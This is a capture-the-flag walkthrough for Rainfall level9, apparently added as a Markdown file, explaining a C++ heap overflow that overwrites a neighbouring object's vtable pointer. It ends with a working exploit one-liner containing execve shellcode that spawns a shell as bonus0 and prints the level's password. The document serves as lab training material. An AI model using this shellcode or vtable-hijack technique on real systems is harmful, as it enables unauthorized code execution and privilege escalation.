@@ -1,0 +1,128 @@
+# Walkthrough Level9
+
+## Introduction
+Level9 concludes the main sequence of the Rainfall series by venturing into C++ object exploitation. This challenge centers on an unsafe `memcpy` operation that overflows an object's internal buffer on the heap. The goal is to spill over into a neighboring object and overwrite its virtual method table (vtable) pointer. By hijacking this vtable, we can redirect a subsequent method call straight into our injected shellcode.
+
+## Security Checks
+The binary again carries no meaningful protections:
+
+```bash
+level9@RainFall:~$ checksec --file level9 
+RELRO           STACK CANARY      NX            PIE             RPATH      RUNPATH      FILE
+No RELRO        No canary found   NX disabled   No PIE          No RPATH   No RUNPATH   level9
+```
+**Key observations:**
+> **No RELRO** : The GOT can be overwritten.
+
+> **No stack canary** : Return addresses are unguarded.
+
+> **NX disabled** : The stack is executable — shellcode runs without restriction.
+
+> **No PIE** : Addresses are deterministic every run.
+
+### Analyzing `level9`
+
+```
+-rwsr-s---+ 1 bonus0 users 6720 Mar  6  2016 level9
+```
+
+SUID and SGID are set — execution inherits `bonus0`'s identity. This is the final numbered level; cracking it opens the bonus track.
+
+## **Debugging**  
+
+```
+level9@RainFall:~$ ./level9 
+level9@RainFall:~$ ./level9 hello world
+level9@RainFall:~$ ./level9 `python -c 'print("A" * 120)'`
+Segmentation fault (core dumped) 
+```
+
+Three observations jump out:  
+
+1. No arguments — no output, silent exit.  
+2. Short arguments — also no output.  
+3. A 120-character argument — the program crashes with a segmentation fault.  
+
+A segfault triggered by oversized input is the hallmark of a **buffer overflow vulnerability**. We bring in Dogbolt to decompile the binary and understand the surrounding logic before crafting an exploit.
+
+## **Code Analysis**
+
+### **1. `setAnnotation` function**
+```c
+void *__cdecl N::setAnnotation(N *this, char *s)
+{
+  size_t v2; // eax
+
+  v2 = strlen(s);
+  return memcpy((char *)this + 4, s, v2);
+}
+```
+- `setAnnotation` calculates the length of `s` with `strlen`, then copies every byte of it into the object at offset 4 — **no size check whatsoever**. Whatever fits in the object's allocated space is merely a suggestion.
+
+### **2. `N` Constructor**
+```c
+void __cdecl N::N(N *this, int a2)
+{
+  *(_DWORD *)this = off_8048848;
+  *((_DWORD *)this + 26) = a2;
+}
+```
+- The constructor writes a **vtable pointer** (`off_8048848`) into the first 4 bytes of the object.
+- It stores an integer `a2` at offset `26 × 4 = 104 bytes` — right at the tail of the 108-byte object.
+
+### **3. `main` function**
+```c
+int __cdecl main(int argc, const char **argv, const char **envp)
+{
+  N *v3; // ebx
+  N *v4; // ebx
+  N *v6; // [esp+1Ch] [ebp-8h]
+
+  if ( argc <= 1 )
+    _exit(1);
+
+  v3 = (N *)operator new(0x6Cu);
+  N::N(v3, 5);
+  v6 = v3;
+  
+  v4 = (N *)operator new(0x6Cu);
+  N::N(v4, 6);
+  
+  N::setAnnotation(v6, (char *)argv[1]);
+
+  return (**(int (__cdecl ***)(N *, N *))v4)(v4, v6);
+}
+```
+
+### Finding the Vulnerability
+The critical flaw:
+- `setAnnotation` writes user input starting at offset 4 of `v3`.
+- `v3` is 108 bytes (`0x6C`) in size, meaning the annotation region is `108 - 4 = 104` bytes.
+- If the input exceeds 104 bytes, it spills into adjacent heap memory — specifically into `v4`, which was allocated immediately after `v3`.
+- `v4`'s first 4 bytes are its **vtable pointer**. If we overwrite them, the final `(**(int (***)())v4)(v4, v6)` call dereferences our fake vtable and jumps to whatever address we planted there.
+
+```
+void *__cdecl N::setAnnotation(N *this, char *s)
+{
+  size_t v2; // eax
+
+  v2 = strlen(s);
+  return memcpy((char *)this + 4, s, v2);
+}
+```
+#### What We Know
+1. The program requires **at least one argument** to proceed past the `_exit(1)` guard.
+2. It allocates **two objects** of exactly **108 bytes** each using `operator new(0x6Cu)`.
+3. `setAnnotation` copies `argv[1]` into `v3` starting at byte 4, with **no length check**.
+4. The final line dereferences `v4`'s vtable pointer and calls the function it points to — handing us arbitrary code execution if we control that pointer.
+
+**The strategy:** place shellcode at the very start of our payload (which lands at `v3 + 4`), then pad to 108 bytes, then append the address of `v3 + 4` — so that `v4`'s vtable pointer now points back into our shellcode.
+
+## Proof-of-Concept (Working Exploit) 
+``` bash
+level9@RainFall:~$ ./level9 `python -c 'print("\x0c\xa0\x04\x08"+ "\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80\x31\xc0\x40\xcd\x80" + "A"*76 + "\x0c\xa0\x04\x08")'`
+$ whoami
+bonus0
+$ cat /home/user/bonus0/.pass
+f3f0004b6f364cb5a4147e9ef827fa922a4861408845c26b6971ad770d906728
+```
